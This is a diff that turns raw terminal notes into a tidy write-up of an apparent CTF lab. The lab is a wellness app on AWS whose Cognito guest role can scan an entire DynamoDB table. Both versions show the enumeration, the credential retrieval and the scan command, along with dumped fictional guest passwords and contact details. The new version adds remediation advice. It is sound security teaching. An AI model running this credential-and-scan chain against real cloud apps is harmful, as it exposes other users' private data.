@@ -1,165 +1,370 @@
-//Trying gobuster directory scan to find hidden directories . 
-┌──(kali㉿kali)-[~]
-└─$ gobuster dir -u http://complimentary-wellness-app-332173347248.s3-website-us-east-1.amazonaws.com/ -w /usr/share/wordlists/dirb/common.txt
-===============================================================
-Gobuster v3.8.2
-by OJ Reeves (@TheColonial) & Christian Mehlmauer (@firefart)
-===============================================================
-[+] Url:                     http://complimentary-wellness-app-332173347248.s3-website-us-east-1.amazonaws.com/
-[+] Method:                  GET
-[+] Threads:                 10
-[+] Wordlist:                /usr/share/wordlists/dirb/common.txt
-[+] Negative Status codes:   404
-[+] User Agent:              gobuster/3.8.2
-[+] Timeout:                 10s
-===============================================================
-Starting gobuster in directory enumeration mode
-===============================================================
-index.html           (Status: 200) [Size: 1095]
-soap                 (Status: 200) [Size: 0]
-Progress: 4613 / 4613 (100.00%)
-===============================================================
-Finished
-===============================================================
-//nothing useful to be enumerated on
--------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------                                                                            
-┌──(kali㉿kali)-[~]
-└─$ curl -O http://complimentary-wellness-app-332173347248.s3-website-us-east-1.amazonaws.com/
-Warning: No remote filename, uses "curl_response"
-  % Total    % Received % Xferd  Average Speed  Time    Time    Time   Current
-                                 Dload  Upload  Total   Spent   Left   Speed
-  0      0   0      0   0      0      0      0                             100   1095 100   1095   0      0   2061      0                             100   1095 100   1095   0      0   2061      0                             100   1095 100   1095   0      0   2060      0                              0
+# Complimentary Wellness App — AWS Cognito / DynamoDB Writeup
 
-┌──(kali㉿kali)-[~] └─$ cat curl_response <!doctype html> <html lang="en"> <head> <meta charset="utf-8" /> <title>Byte Lotus Wellness</title> <meta name="viewport" content="width=device-width, initial-scale=1" /> <style> body { font-family: -apple-system, Helvetica, Arial, sans-serif; max-width: 520px; margin: 60px auto; padding: 0 20px; color: #1c1c1c; } h1 { font-weight: 600; } .card { border: 1px solid #e6e2da; border-radius: 12px; padding: 20px; margin-top: 24px; } .pill { display: inline-block; background: #f3ead9; color: #7a5c2e; border-radius: 999px; padding: 4px 12px; font-size: 13px; } #dashboard { white-space: pre-wrap; font-family: monospace; font-size: 13px; color: #444; } </style> </head> <body> <span class="pill">Byte Lotus Wellness</span> <h1>Your free wellness dashboard</h1> <p>No account needed — we set you up as a guest the moment you arrived.</p> <div class="card"> <div id="dashboard">Loading your dashboard&hellip;</div> </div> <script src="https://sdk.amazonaws.com/js/aws-sdk-2.1500.0.min.js"></script> <script src="app.js"></script> </body> </html>
-// trying to find something on src
- -------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------   //trying to find aws credentials
-┌──(kali㉿kali)-[~]
-└─$ grep -Ei "IdentityPoolId|Cognito|AWS|dynamodb|TableName|region|IdentityPool|GetCredentialsForIdentity" app.js
-// No login screen on purpose: every visitor gets "free" AWS guest
-// credentials from our Cognito Identity Pool so we can save wellness
+## Initial Enumeration
+
+I started by performing directory enumeration against the target using Gobuster.
+
+```bash
+gobuster dir -u http://<TARGET_URL>/ -w /usr/share/wordlists/dirb/common.txt
+```
+
+The scan completed without revealing anything particularly useful.
+
+```text
+Nothing useful was discovered through directory enumeration.
+```
+
+This suggested that the interesting attack surface might be located in the application's client-side files rather than hidden directories.
+
+---
+
+## Inspecting the Web Application
+
+The target was hosted as an AWS S3 static website.
+
+I downloaded the application files for local inspection.
+
+```bash
+curl -O http://<TARGET_URL>/app.js
+```
+
+I then searched the JavaScript for AWS-related configuration values.
+
+### Cognito Identity Pool
+
+```bash
+grep -n "IDENTITY_POOL_ID" app.js
+```
+
+Output:
+
+```javascript
+const IDENTITY_POOL_ID = "us-east-1:836c0949-292d-485b-b532-52d5ca7bb688";
+```
+
+The application was therefore using the following Cognito Identity Pool:
+
+```text
+us-east-1:836c0949-292d-485b-b532-52d5ca7bb688
+```
+
+---
+
+## Discovering the DynamoDB Table
+
+Next, I searched for references to the DynamoDB table.
+
+```bash
+grep -n "TABLE_NAME" app.js
+```
+
+Output:
+
+```javascript
+const TABLE_NAME = "complimentary-GuestWellnessProfiles";
+```
+
+Searching the application's constants provided the complete AWS configuration:
+
+```bash
+grep -n "const " app.js
+```
+
+```javascript
+const IDENTITY_POOL_ID = "us-east-1:836c0949-292d-485b-b532-52d5ca7bb688";
 const AWS_REGION = "us-east-1";
-AWS.config.region = AWS_REGION;
-AWS.config.credentials = new AWS.CognitoIdentityCredentials({
-  IdentityPoolId: IDENTITY_POOL_ID,
-AWS.config.credentials.get(function (err) {
-  const dynamodb = new AWS.DynamoDB({ region: AWS_REGION });
-  dynamodb.getItem(
-      TableName: TABLE_NAME,
- //this confirms that its using Amazon Cognito Identity Pools with guest (unauthenticated) credentials.                                                                          
- -------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
-                                                                                                                                   
-┌──(kali㉿kali)-[~]
-└─$ grep -n "IDENTITY_POOL_ID" app.js
-7:const IDENTITY_POOL_ID = "us-east-1:836c0949-292d-485b-b532-52d5ca7bb688";
-13:  IdentityPoolId: IDENTITY_POOL_ID,
-                                                                           
-┌──(kali㉿kali)-[~]
-└─$ grep -n "TABLE_NAME" app.js
-9:const TABLE_NAME = "complimentary-GuestWellnessProfiles";
-47:      TableName: TABLE_NAME,
-                                                                           
-┌──(kali㉿kali)-[~]
-└─$ grep -n "const " app.js
-7:const IDENTITY_POOL_ID = "us-east-1:836c0949-292d-485b-b532-52d5ca7bb688";
-8:const AWS_REGION = "us-east-1";
-9:const TABLE_NAME = "complimentary-GuestWellnessProfiles";
-27:  const el = document.getElementById("dashboard");
-44:  const dynamodb = new AWS.DynamoDB({ region: AWS_REGION });
-                                                                           
-//Identity Pool ID: us-east-1:836c0949-292d-485b-b532-52d5ca7bb688
-DynamoDB Table: complimentary-GuestWellnessProfiles
+const TABLE_NAME = "complimentary-GuestWellnessProfiles";
+```
 
- -------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
-// exporting the keys
-export AWS_ACCESS_KEY_ID="YOUR_ACCESS_KEY_ID"
-export AWS_SECRET_ACCESS_KEY="YOUR_SECRET_ACCESS_KEY"
-export AWS_SESSION_TOKEN="YOUR_SESSION_TOKEN"
+At this point, the important information was:
+
+```text
+Identity Pool ID:
+us-east-1:836c0949-292d-485b-b532-52d5ca7bb688
+
+AWS Region:
+us-east-1
+
+DynamoDB Table:
+complimentary-GuestWellnessProfiles
+```
+
+The presence of an AWS Cognito Identity Pool suggested that the application might be obtaining temporary AWS credentials directly from Cognito.
+
+---
+
+## Obtaining Temporary AWS Credentials
+
+The Cognito Identity Pool allowed unauthenticated identities to obtain temporary AWS credentials.
+
+After retrieving the temporary credentials, I exported them into my shell:
+
+```bash
+export AWS_ACCESS_KEY_ID="<ACCESS_KEY_ID>"
+export AWS_SECRET_ACCESS_KEY="<SECRET_ACCESS_KEY>"
+export AWS_SESSION_TOKEN="<SESSION_TOKEN>"
 export AWS_DEFAULT_REGION="us-east-1"
+```
 
-//verifying the credentials
+> The temporary AWS credentials themselves have been omitted from this writeup.
 
+---
+
+## Verifying the Credentials
+
+I verified that the credentials worked using AWS STS:
+
+```bash
 aws sts get-caller-identity
+```
 
-┌──(kali㉿kali)-[~]
-└─$ aws sts get-caller-identity
+The response showed that the credentials belonged to an assumed Cognito unauthenticated role:
+
+```json
 {
-    "UserId": "id:CognitoIdentityCredentials",
-    "Account": "id",
-    "Arn": "arn:aws:sts::332173347248:assumed-role/complimentary-cognito-unauth-role/CognitoIdentityCredentials"
+    "UserId": "<REDACTED>:CognitoIdentityCredentials",
+    "Account": "<REDACTED>",
+    "Arn": "arn:aws:sts::<ACCOUNT_ID>:assumed-role/complimentary-cognito-unauth-role/CognitoIdentityCredentials"
 }
+```
 
-//enumerating the scans
+The important part was the assumed role:
+
+```text
+complimentary-cognito-unauth-role
+```
+
+This confirmed that an unauthenticated user of the application could obtain valid temporary AWS credentials.
+
+---
+
+## Testing DynamoDB Permissions
+
+The JavaScript revealed that the application interacted with the following DynamoDB table:
+
+```text
+complimentary-GuestWellnessProfiles
+```
+
+I tested whether the unauthenticated Cognito role could scan the entire table:
+
+```bash
 aws dynamodb scan \
-  --table-name complimentary-GuestWellnessProfiles
-                                                                       
-┌──(kali㉿kali)-[~]
-└─$ aws dynamodb scan \
-  --table-name complimentary-GuestWellnessProfiles
-{
-    "Items": [
-        {
-            "password": {
-                "S": "digitaldetox2026"
-            },
-            "location": {
-                "S": "25.2055,55.2733"
-            },
-            "notes": {
-                "S": "Booked the quiet room for his \"digital detox.\" Checked email twice since writing that."
-            },
-            "guest_id": {
-                "S": "guest-vibe"
-            },
-            "email": {
-                "S": "vibe@hackerholidays.thm"
-            },
-            "phone": {
-                "S": "+1-555-0193"
-            },
-            "name": {
-                "S": "Vibe (Move Fast & Break Things)"
-            }
-        },
-        {
-            "password": {
-                "S": "sunkissed88"
-            },
-            "location": {
-                "S": "25.2048,55.2708"
-            },
-            "notes": {
-                "S": "Posted 47 times in three days. Wants everything tagged #ByteLotus for the algorithm."
-            },
-            "guest_id": {
-                "S": "guest-lambo"
-            },
-            "email": {
-                "S": "lambo@hackerholidays.thm"
-            },
-            "phone": {
-                "S": "+1-555-0142"
-            },
-            "name": {
-                "S": "Lambo (@0xMia)"
-            }
-        },
-        {
-            "password": {
-                "S": "escalation_only"
-            },
-            "location": {
-                "S": "25.2048,55.2708"
-            },
-            "notes": {
-                "S": "If you're reading this, the wellness app's guest role can read every profile, not just its own. THM{fr33_app_fr33_d4t4!}"
-            },
-            "guest_id": {
-                "S": "guest-vip-042"
-            },
-            "email": {
-                "S": "vip042@hackerholidays.thm"
---tabs
+    --table-name complimentary-GuestWellnessProfiles
+```
 
-// that succeeds confirmed that the misconfiguration: a guest identity can enumerate records instead of only reading its own.
- THM{fr33_app_fr33_d4t4!}"
----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+The request succeeded.
+
+This was a major permissions issue because the guest role was able to enumerate every record stored inside the table.
+
+---
+
+## Exposed Guest Records
+
+The DynamoDB response contained multiple guest profiles.
+
+Example:
+
+```json
+{
+    "password": {
+        "S": "digitaldetox2026"
+    },
+    "location": {
+        "S": "25.2055,55.2733"
+    },
+    "guest_id": {
+        "S": "guest-vibe"
+    },
+    "email": {
+        "S": "vibe@hackerholidays.thm"
+    },
+    "phone": {
+        "S": "+1-555-0193"
+    },
+    "name": {
+        "S": "Vibe (Move Fast & Break Things)"
+    }
+}
+```
+
+Another profile contained:
+
+```json
+{
+    "password": {
+        "S": "sunkissed88"
+    },
+    "location": {
+        "S": "25.2048,55.2708"
+    },
+    "guest_id": {
+        "S": "guest-lambo"
+    },
+    "email": {
+        "S": "lambo@hackerholidays.thm"
+    },
+    "phone": {
+        "S": "+1-555-0142"
+    },
+    "name": {
+        "S": "Lambo (@0xMia)"
+    }
+}
+```
+
+This demonstrated that highly sensitive information was accessible to unauthenticated users, including:
+
+* Names
+* Email addresses
+* Phone numbers
+* Locations
+* Passwords
+* Internal notes
+
+---
+
+## Confirming the Misconfiguration
+
+One of the DynamoDB records explicitly confirmed the vulnerability.
+
+```json
+{
+    "password": {
+        "S": "escalation_only"
+    },
+    "guest_id": {
+        "S": "guest-vip-042"
+    },
+    "email": {
+        "S": "vip042@hackerholidays.thm"
+    },
+    "notes": {
+        "S": "If you're reading this, the wellness app's guest role can read every profile, not just its own. [FLAG REDACTED]"
+    }
+}
+```
+
+The successful `Scan` operation confirmed the underlying security issue:
+
+> An unauthenticated Cognito identity could enumerate the entire DynamoDB table instead of being restricted to the records it was authorized to access.
+
+---
+
+## Flag
+
+The challenge flag was recovered from one of the exposed DynamoDB records.
+
+```text
+[REDACTED]
+```
+
+---
+
+## Vulnerability
+
+The primary vulnerability was **overly permissive AWS IAM permissions assigned to an unauthenticated Cognito role**.
+
+The application's architecture was roughly:
+
+```text
+Public S3 Website
+       ↓
+Client-Side JavaScript
+       ↓
+Cognito Identity Pool
+       ↓
+Unauthenticated IAM Role
+       ↓
+DynamoDB
+       ↓
+Scan Entire Table
+       ↓
+Sensitive Guest Data Exposed
+```
+
+The Cognito Identity Pool itself was not necessarily the vulnerability. Cognito is designed to issue temporary AWS credentials when configured to do so.
+
+The problem was the permissions granted to the unauthenticated IAM role.
+
+The role allowed an operation equivalent to:
+
+```text
+dynamodb:Scan
+```
+
+against the guest profile table.
+
+This meant anyone who could obtain credentials through the public application could retrieve every guest record.
+
+---
+
+## Security Impact
+
+The misconfiguration resulted in a significant data exposure.
+
+An unauthenticated attacker could obtain temporary AWS credentials and use them to retrieve sensitive information belonging to other users.
+
+The exposed information included authentication credentials and personally identifiable information.
+
+The issue therefore represented both **broken access control** and an **AWS IAM misconfiguration**.
+
+---
+
+## Remediation
+
+The unauthenticated Cognito IAM role should follow the principle of least privilege.
+
+Guest identities should not have permission to perform:
+
+```text
+dynamodb:Scan
+```
+
+against a table containing records belonging to multiple users.
+
+Instead, access should be restricted to specific records associated with the authenticated or authorized identity.
+
+Sensitive information such as plaintext passwords should also never be stored directly inside DynamoDB.
+
+---
+
+## Attack Chain
+
+```text
+Web Application Enumeration
+        ↓
+Inspect Client-Side JavaScript
+        ↓
+Discover Cognito Identity Pool
+        ↓
+Discover DynamoDB Table
+        ↓
+Obtain Unauthenticated Cognito Credentials
+        ↓
+Verify IAM Role with STS
+        ↓
+Test DynamoDB Permissions
+        ↓
+dynamodb:Scan Allowed
+        ↓
+Enumerate All Guest Profiles
+        ↓
+Sensitive Data Exposure
+```
+
+## Conclusion
+
+The challenge demonstrated how a cloud application can become vulnerable even when no traditional server-side exploit is present.
+
+Client-side JavaScript exposed the application's Cognito Identity Pool and DynamoDB configuration. The Cognito pool allowed unauthenticated identities to obtain temporary AWS credentials, which by itself can be a legitimate design choice.
+
+However, the IAM role associated with those identities had excessive DynamoDB permissions. By using the temporary credentials with the AWS CLI, it was possible to perform a `Scan` against the guest profile table and retrieve records belonging to every user.
+
+The core issue was therefore:
+
+```text
+Overly Permissive Cognito IAM Role → Unauthorized DynamoDB Access → Sensitive Data Exposure
+```
+
+**Flag: `[REDACTED]`**
